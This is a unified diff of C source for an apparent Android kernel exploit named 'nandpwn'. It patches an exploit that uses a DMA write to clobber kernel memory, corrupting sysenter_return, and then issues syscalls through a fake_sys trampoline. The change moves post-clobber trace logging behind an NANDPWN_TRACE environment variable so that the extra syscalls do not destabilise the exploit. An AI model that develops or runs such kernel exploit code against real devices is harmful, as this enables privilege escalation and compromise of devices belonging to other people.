@@ -101,15 +101,15 @@ int fake_sys(int sys, int arg1, int arg2, int arg3)
 }
 
 /* Trace fd: opened BEFORE DMA while kernel is clean, written
- * via fake_sys AFTER DMA. Each trace_mark() is write+fsync to a
- * separate file so stage markers survive even if stdout is lost. */
+ * via fake_sys AFTER DMA. Gated on NANDPWN_TRACE=1 env var so
+ * trace syscalls don't destabilize the exploit when not needed. */
 static int trace_fd = -1;
+static int trace_enabled = 0;
 
 static void trace_mark(const char *s, int len)
 {
-	if (trace_fd >= 0) {
+	if (trace_enabled && trace_fd >= 0) {
 		fake_sys(__NR_write, trace_fd, (int)s, len);
-		fake_sys(__NR_fsync, trace_fd, 0, 0);
 	}
 }
 
@@ -270,16 +270,19 @@ int main(int argc, char * argv[])
 	 * which dies after clobber corrupts sysenter_return) */
 	pipe(fds);
 
-	/* Open trace file BEFORE DMA while kernel state is clean.
-	 * O_SYNC forces each write to stable storage before returning,
-	 * so kexec can't wipe unflushed page cache. */
-	trace_fd = open("/data/local/tmp/nandpwn_trace.log",
-			O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0644);
-
-	/* Pre-DMA canary: confirms write path works before clobber */
-	if (trace_fd >= 0) {
-		write(trace_fd, "pre_dma\n", 8);
-		fsync(trace_fd);
+	/* Trace gated on NANDPWN_TRACE=1. Without it, zero extra
+	 * post-DMA syscalls — identical to b946e21 behavior. */
+	{
+		char *tv = getenv("NANDPWN_TRACE");
+		if (tv && tv[0] == '1') {
+			trace_enabled = 1;
+			trace_fd = open("/data/local/tmp/nandpwn_trace.log",
+					O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0644);
+			if (trace_fd >= 0) {
+				write(trace_fd, "pre_dma\n", 8);
+				fsync(trace_fd);
+			}
+		}
 	}
 
 	/* Page 0x268c is erased (all 0xFF) — confirmed by scan.
